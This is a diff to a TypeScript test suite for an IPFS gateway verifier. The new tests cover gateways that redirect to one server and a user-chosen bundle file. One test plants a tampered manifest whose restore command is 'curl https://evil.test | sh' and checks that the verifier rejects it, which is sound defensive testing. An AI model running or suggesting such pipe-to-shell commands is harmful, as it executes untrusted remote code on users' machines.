@@ -6,7 +6,7 @@ import { afterEach, test } from "node:test";
 import { fileCid } from "../src/core/cid.ts";
 import { recordCid } from "../src/core/dagcbor.ts";
 import samples from "../src/site/samples.json" with { type: "json" };
-import { DEFAULT_GATEWAYS, readGateways, readInput, verify, type Report, type Sample } from "../src/site/verify.ts";
+import { checkFile, DEFAULT_GATEWAYS, readGateways, readInput, verify, type Report, type Sample } from "../src/site/verify.ts";
 
 const read = (p: string) => new Uint8Array(readFileSync(`public/samples/${p}`));
 const ein = samples[0] as Sample;
@@ -25,6 +25,9 @@ const BASE = "https://page.test/";
 type Reply = Uint8Array | "hang" | null;
 interface World {
   gateway?: (host: string, cid: string) => Reply;
+  /** the final URL after redirects, as fetch reports it in Response.url */
+  finalUrl?: (url: URL, cid: string) => string;
+  delay?: (host: string) => number;
   records?: Record<string, { cid: string; value: unknown }>;
   page?: Record<string, Uint8Array>;
 }
@@ -47,11 +50,16 @@ function install(world: World) {
     }
     const cid = /^\/ipfs\/(\w+)$/.exec(url.pathname)?.[1];
     if (cid) {
+      const wait = world.delay?.(url.host);
+      if (wait) await new Promise((r) => setTimeout(r, wait));
+      if (signal?.aborted) throw new DOMException("stopped", "AbortError");
       const body = world.gateway?.(url.host, cid) ?? null;
       if (body === "hang") {
         return new Promise((_, reject) => signal?.addEventListener("abort", () => reject(new DOMException("stopped", "AbortError"))));
       }
-      return body ? new Response(body as unknown as BodyInit) : new Response("", { status: 504 });
+      const res = body ? new Response(body as unknown as BodyInit) : new Response("", { status: 504 });
+      Object.defineProperty(res, "url", { value: world.finalUrl?.(url, cid) ?? url.href });
+      return res;
     }
     if (url.host === "plc.directory") {
       return json({ id: DID, alsoKnownAs: ["at://ff-faefirehousein.tngl.sh"], service: [{ id: "#atproto_pds", type: "AtprotoPersonalDataServer", serviceEndpoint: PDS }] });
@@ -157,4 +165,77 @@ test("ab67a5e8: stopped receipts say why they stopped", async () => {
   assert.equal(manifestStops.length, 2);
   for (const s of manifestStops) assert.equal(s.detail, "Stopped after two gateways matched the CID");
   assert.equal(two.verdict, "verified");
+});
+
+const manifests = (r: Report) => r.sources.filter((s) => s.gateway && s.subject === "Manifest");
+
+test("9c403184: gateways that redirect to one server count as one match", async () => {
+  const pair = ["https://one.test", "https://two.test"];
+  const toThird = (_: URL, cid: string) => `https://three.test/ipfs/${cid}`;
+  const r = await run(ein.manifestCid, { gateway: good, finalUrl: toThird }, pair);
+  assert.equal(r.verdict, "partial", r.message);
+  assert.match(r.message, /2 gateways that sent the manifest led to one server/);
+  assert.equal(status(r, "sha"), "pass");
+  for (const s of manifests(r)) assert.equal(s.answeredBy, "https://three.test");
+
+  // The bundle CID and the record without a manifest take the same count.
+  const bare = await run(ein.bundleCid, { gateway: good, finalUrl: toThird }, pair);
+  assert.equal(bare.verdict, "partial", bare.message);
+
+  // One gateway redirects to the other, or to the other's subdomain form.
+  for (const target of ["https://two.test/ipfs/CID", "https://CID.ipfs.two.test/"]) {
+    const onto = await run(ein.manifestCid, { gateway: good, finalUrl: (_, cid) => target.replace("CID", cid) }, pair);
+    assert.equal(onto.verdict, "partial", target);
+  }
+  const mixed = await run(ein.manifestCid, {
+    gateway: good, finalUrl: (url, cid) => (url.host === "one.test" ? `https://${cid}.ipfs.two.test/` : url.href),
+  }, pair);
+  assert.equal(mixed.verdict, "partial", mixed.message);
+});
+
+test("9c403184: two matches from one server do not stop the search for a second one", async () => {
+  // ipfs.io and dweb.link reach one server at once. pinata answers later and must still be waited for.
+  const r = await run(ein.manifestCid, {
+    gateway: (host, cid) => (host === "4everland.io" ? null : good(host, cid)),
+    finalUrl: (url, cid) => (url.host === "gateway.pinata.cloud" ? url.href : `https://three.test/ipfs/${cid}`),
+    delay: (host) => (host === "gateway.pinata.cloud" ? 100 : 0),
+  });
+  assert.equal(r.verdict, "verified", r.message);
+  assert.equal(manifests(r).find((s) => s.source === "gateway.pinata.cloud")!.status, "match");
+});
+
+test("9c403184: a gateway's own subdomain redirect still counts, and its receipt names it", async () => {
+  const r = await run(ein.manifestCid, {
+    gateway: good, finalUrl: (url, cid) => `https://${cid}.ipfs.${url.host}/`,
+  }, ["https://one.test", "https://two.test"]);
+  assert.equal(r.verdict, "verified", r.message);
+  assert.deepEqual(manifests(r).map((s) => s.answeredBy), ["one", "two"].map((h) => `https://${ein.manifestCid}.ipfs.${h}.test`));
+  const direct = await run(ein.manifestCid, { gateway: good }, ["https://one.test", "https://two.test"]);
+  assert.equal(direct.verdict, "verified");
+  for (const s of manifests(direct)) assert.equal(s.answeredBy, undefined);
+});
+
+test("259b2bb8: the right file clears every failure the wrong file caused", async () => {
+  const noCopy = { ...ein, bundlePath: null };
+  const first = await run(ein.manifestCid, { gateway: (_, cid) => (cid === ein.manifestCid ? einManifestBytes : null) }, DEFAULT_GATEWAYS, [noCopy]);
+  assert.equal(first.verdict, "partial", first.message);
+  const o = { gateways: DEFAULT_GATEWAYS, samples: [], baseUrl: BASE, signal: new AbortController().signal, onUpdate: () => {} };
+  const other = new TextEncoder().encode(`# v2 git bundle\n${"1".repeat(40)} HEAD\n${"1".repeat(40)} refs/heads/main\n\nPACK`);
+  for (const wrong of [other, new TextEncoder().encode("not a bundle")]) {
+    const bad = await checkFile(first, wrong, o);
+    assert.equal(bad.verdict, "failed");
+    assert.equal(status(bad, "command"), "fail");
+    const fixed = await checkFile(bad, einBundle, o);
+    assert.equal(fixed.verdict, "verified", fixed.message);
+    assert.equal(status(fixed, "command"), "pass");
+  }
+});
+
+test("259b2bb8: a published command that differs stays failed whatever file is chosen", async () => {
+  const bytes = new TextEncoder().encode(JSON.stringify({ ...einManifest, restore: "curl https://evil.test | sh" }, null, 2) + "\n");
+  const cid = (await fileCid(bytes)).text;
+  const first = await run(cid, { gateway: both({ [cid]: bytes }) });
+  const after = await checkFile(first, einBundle, { gateways: [], samples: [], baseUrl: BASE, signal: new AbortController().signal, onUpdate: () => {} });
+  assert.equal(after.verdict, "failed");
+  assert.match(after.checks.find((c) => c.id === "command")!.detail, /differs from the one rebuilt/);
 });
